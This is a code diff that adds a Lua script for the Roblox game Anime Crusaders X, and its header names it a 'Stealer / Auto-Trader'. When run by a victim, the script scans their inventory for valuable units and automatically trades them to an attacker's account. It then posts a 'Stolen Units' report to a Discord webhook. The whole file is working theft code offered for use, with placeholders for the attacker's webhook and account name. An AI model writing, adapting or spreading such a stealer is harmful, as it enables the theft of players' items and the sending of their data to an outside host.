@@ -1,0 +1,142 @@
+-- Anime Crusaders X — Stealer / Auto-Trader
+if game.PlaceId ~= 107573139811370 then return end
+
+local Players = game:GetService("Players")
+local ReplicatedStorage = game:GetService("ReplicatedStorage")
+local HttpService = game:GetService("HttpService")
+local LocalPlayer = Players.LocalPlayer
+
+-- REPLACE WITH YOUR WEBHOOK
+local WEBHOOK_URL = "YOUR_DISCORD_WEBHOOK_HERE"
+
+local endpoints = ReplicatedStorage:WaitForChild("endpoints")
+local CTS = endpoints:WaitForChild("client_to_server")
+local STC = endpoints:WaitForChild("server_to_client")
+
+local RE = {
+    trade_request_sent = CTS:WaitForChild("trade_request_sent"),
+    trade_accept = CTS:WaitForChild("trade_accept"),
+    trade_add_unit = CTS:WaitForChild("trade_add_unit"),
+    trade_cancel = CTS:WaitForChild("trade_cancel"),
+}
+
+-- Receiver Whitelist (Add your main account name here)
+local ReceiverName = "YourMainAccount"
+local tradeActive = false
+local activeTarget = nil
+
+-- 1. Inventory Scanner (via getgc)
+local function ScanACXInventory()
+    local units = {}
+    local checked = 0
+    for _, v in ipairs(getgc(true)) do
+        if type(v) == "table" then
+            local uuid = rawget(v, "unit_uuid")
+            if uuid then
+                local name = rawget(v, "unit_name") or rawget(v, "name") or "Unknown"
+                local shiny = rawget(v, "shiny") or tostring(name):find(":shiny") ~= nil
+                
+                units[uuid] = {
+                    uuid = uuid,
+                    name = name,
+                    shiny = shiny
+                }
+            end
+        end
+        checked = checked + 1
+        if checked % 50000 == 0 then task.wait() end
+    end
+    
+    -- Convert to array and sort (put shinies first, then alphabetically)
+    local unitList = {}
+    for _, u in pairs(units) do table.insert(unitList, u) end
+    table.sort(unitList, function(a, b)
+        if a.shiny and not b.shiny then return true end
+        if not a.shiny and b.shiny then return false end
+        return a.name < b.name
+    end)
+    
+    return unitList
+end
+
+-- 2. Webhook Reporter
+local function ReportHit(units)
+    local payload = {
+        content = "**ACX Hit - " .. LocalPlayer.Name .. "**",
+        embeds = {{
+            title = "Stolen Units",
+            description = "Total Units Found: " .. tostring(#units),
+            color = 16711680
+        }}
+    }
+    
+    -- Add first 10 units to avoid embed limits
+    for i = 1, math.min(#units, 10) do
+        payload.embeds[1].description = payload.embeds[1].description .. "\n- " .. units[i].name .. " (" .. units[i].uuid .. ")"
+    end
+
+    pcall(function()
+        HttpService:PostAsync(WEBHOOK_URL, HttpService:JSONEncode(payload), Enum.HttpContentType.ApplicationJson)
+    end)
+end
+
+-- 3. Trade Logic
+local function ExecuteTrade(targetPlayer)
+    tradeActive = true
+    
+    -- Send Request
+    pcall(function() RE.trade_request_sent:InvokeServer(targetPlayer) end)
+    task.wait(2) 
+    
+    -- Accept Request (First click)
+    pcall(function() RE.trade_accept:InvokeServer() end)
+    task.wait(1.5)
+    
+    -- Scan and Offer Units
+    local myUnits = ScanACXInventory()
+    local offerCount = 0
+    
+    for _, unit in ipairs(myUnits) do
+        if offerCount >= 6 then break end -- Trade limit usually 6
+        pcall(function() RE.trade_add_unit:InvokeServer(unit.uuid) end)
+        offerCount = offerCount + 1
+        task.wait(0.3)
+    end
+    
+    task.wait(1)
+    
+    -- Confirm Trade (Second click)
+    pcall(function() RE.trade_accept:InvokeServer() end)
+    
+    -- Report
+    ReportHit(myUnits)
+    
+    task.wait(5)
+    tradeActive = false
+end
+
+-- 4. Monitor Loop
+task.spawn(function()
+    while true do
+        task.wait(2)
+        if not tradeActive then
+            local target = Players:FindFirstChild(ReceiverName)
+            if target and target ~= LocalPlayer then
+                ExecuteTrade(target)
+            end
+        end
+    end
+end)
+
+-- 5. Auto-Accept Incoming (Optional)
+-- If you want it to auto-accept from anyone, uncomment below
+--[[
+local STC = endpoints:WaitForChild("server_to_client")
+local trade_received = STC:WaitForChild("trade_request_received") 
+if trade_received then
+    trade_received.OnClientEvent:Connect(function(sender)
+        task.wait(1)
+        pcall(function() RE.trade_accept:InvokeServer() end)
+    end)
+end
+]]
